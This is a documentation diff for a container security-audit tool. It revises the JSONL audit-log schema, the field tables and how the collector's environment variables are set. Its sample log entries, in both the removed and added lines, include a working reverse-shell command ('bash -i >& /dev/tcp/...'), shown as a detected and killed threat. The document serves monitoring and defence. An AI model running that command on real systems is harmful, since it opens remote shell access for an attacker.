@@ -9,36 +9,40 @@ For the detection engine that *produces* these events (threat levels, automated 
 All security events are logged to `~/.coi/audit/<container-name>.jsonl`:
 
 ```json
-{"timestamp":"2026-02-18T10:23:45Z","container":"coi-abc123-1","type":"process","threat":"reverse_shell","command":"bash -i >& /dev/tcp/10.0.0.1/4444 0>&1","severity":"critical","action":"killed"}
-{"timestamp":"2026-02-18T10:24:01Z","container":"coi-abc123-1","type":"filesystem","threat":"large_write","bytes":104857600,"severity":"high","action":"paused"}
-{"timestamp":"2026-02-18T10:25:30Z","container":"coi-abc123-1","type":"network","threat":"private_network","dest":"192.168.1.100:22","severity":"warning","action":"logged"}
+{"id":"6f3f9db2-4c7a-4a1e-9b8e-2d1c0a5e7f41","timestamp":"2026-02-18T10:23:45.123456789Z","level":"critical","category":"process","title":"Reverse shell detected","description":"Process 'bash -i >& /dev/tcp/10.0.0.1/4444 0>&1' (PID 4321) matches reverse shell pattern 'bash -i'","evidence":{"process":{"pid":4321,"command":"bash -i >& /dev/tcp/10.0.0.1/4444 0>&1","user":"code","pattern":"bash -i","indicators":["bash -i"]}},"action":"killed"}
+{"id":"2c8e1a44-0d5b-4f7c-a3e9-8b6f2d190c57","timestamp":"2026-02-18T10:24:01.005432100Z","level":"high","category":"filesystem","title":"Large workspace write detected","description":"Write 100.00 MB at 25.00 MB/sec (threshold: 50.00 MB)","evidence":{"file_write":{"write_bytes_mb":100,"write_rate_mb_per_sec":25,"threshold_mb":50,"duration":"4s"}},"action":"paused"}
+{"id":"9b1d7e02-5a3c-4c8f-b6d4-0e2a8c471f36","timestamp":"2026-02-18T10:25:30.892017400Z","level":"high","category":"network","title":"Unexpected network connection","description":"Connection to 192.168.1.100:22: private network address","evidence":{"network":{"connection":{"protocol":"tcp","local_addr":"10.47.62.5:51234","remote_addr":"192.168.1.100:22","state":"ESTABLISHED","suspicious":true,"suspect_reason":"private network address"},"reason":"private network address","remote_host":"192.168.1.100"}},"action":"alerted"}
 ```
 
 Network events from nftables are logged separately to `~/.coi/audit/<container-name>-nft.jsonl`.
 
 ### Audit Log Field Reference
 
-Every JSONL event contains these common fields:
+Every JSONL threat event contains these fields:
 
 | Field | Type | Description |
 |-------|------|-------------|
-| `timestamp` | string | ISO 8601 UTC timestamp of the event |
-| `container` | string | Container name (e.g., `coi-abc123-1`) |
-| `type` | string | Event category: `process`, `filesystem`, or `network` |
-| `threat` | string | Threat identifier (see the tables in [Security Monitoring](Security-Monitoring#threat-detection) for values) |
-| `severity` | string | `info`, `warning`, `high`, or `critical` |
-| `action` | string | Response taken: `logged`, `alerted`, `paused`, or `killed` |
+| `id` | string | Unique event ID (UUID) |
+| `timestamp` | string | RFC 3339 UTC timestamp of the event |
+| `level` | string | Threat level: `info`, `warning`, `high`, or `critical` |
+| `category` | string | Event category: `process`, `network`, `filesystem`, `environment`, `auth`, `proc_event`, or a sensitive-file category such as `credential_access` / `persistence` |
+| `title` | string | Short summary, e.g. `Reverse shell detected` |
+| `description` | string | Detailed explanation (command, PID, byte counts, destination, ...) |
+| `action` | string | Response taken: `logged`, `alerted`, `paused`, `killed`, or `deduplicated` (repeat of a recently alerted threat) |
+| `evidence` | object | Nested, threat-specific supporting data — exactly one sub-object is set per event |
 
-Type-specific fields:
+Evidence sub-objects (typed per threat kind, serialized with `omitempty`):
 
-| Field | Present when | Description |
+| Evidence key | Emitted for | Example fields |
 |-------|-------------|-------------|
-| `command` | `type = "process"` | Full command string of the suspicious process |
-| `pid` | `type = "process"` | Process ID |
-| `bytes` | `type = "filesystem"` | Bytes read or written that triggered the threshold |
-| `path` | `type = "filesystem"` | File path involved (when available) |
-| `dest` | `type = "network"` | Destination address and port (e.g., `192.168.1.100:22`) |
-| `proto` | `type = "network"` | Protocol: `tcp` or `udp` |
+| `evidence.process` | Suspicious processes and environment scanning | `pid`, `command`, `pattern`, `indicators` |
+| `evidence.network` | Unexpected network connections | `connection` (with `protocol`, `local_addr`, `remote_addr`, `state`), `reason`, `remote_host` |
+| `evidence.filesystem` | Large workspace reads | `read_bytes_mb`, `read_rate_mb_per_sec`, `threshold_mb` |
+| `evidence.file_write` | Large workspace writes | `write_bytes_mb`, `write_rate_mb_per_sec`, `threshold_mb` |
+| `evidence.sensitive_file` | Sensitive-file access (fanotify) | `path`, `access`, `pid` |
+| `evidence.process_count` | Fork-bomb / spawn-rate spikes | `count`, `threshold`, `delta` |
+| `evidence.auth_log` | auth.log / syslog pattern matches | `log_file`, `line`, `pattern` |
+| `evidence.proc_event` | Netlink PROC_EVENTS detections | `pid`, `command`, `pattern` |
 
 NFT network events (written to `<container-name>-nft.jsonl`) additionally include:
 
@@ -171,7 +175,7 @@ coi audit coi-abc123-1 --follow | jq -r '.type' | sort | uniq -c
 
 ### Tuning the In-Container Agent
 
-The collector intervals can be adjusted via environment variables before launching `coi audit`:
+The collector script reads these environment variables:
 
 | Variable | Default | Effect |
 |----------|---------|--------|
@@ -179,10 +183,16 @@ The collector intervals can be adjusted via environment variables before launchi
 | `COI_AUDIT_PROC_INTERVAL` | `2` | Seconds between `ps` snapshots |
 | `COI_AUDIT_HEARTBEAT_INTERVAL` | `10` | Seconds between heartbeat events |
 
+The collector runs *inside the container* (it is launched via `incus exec`, which does not forward the host environment), so **setting these variables on the host before running `coi audit` has no effect**. They must be present in the container's exec environment, e.g. via Incus instance config:
+
 ```bash
 # Higher-resolution process tracking (1 s intervals)
-COI_AUDIT_PROC_INTERVAL=1 coi audit coi-abc123-1 --follow
+# (add --project <name> if you changed [incus] project from its "default")
+incus config set coi-abc123-1 environment.COI_AUDIT_PROC_INTERVAL=1
+coi audit coi-abc123-1 --follow
 ```
+
+Note that COI's own env plumbing (`[defaults] environment` / `forward_env`) applies to the AI-tool session it launches, not to the separate `incus exec` that runs the audit collector.
 
 ### Resource Overhead
 
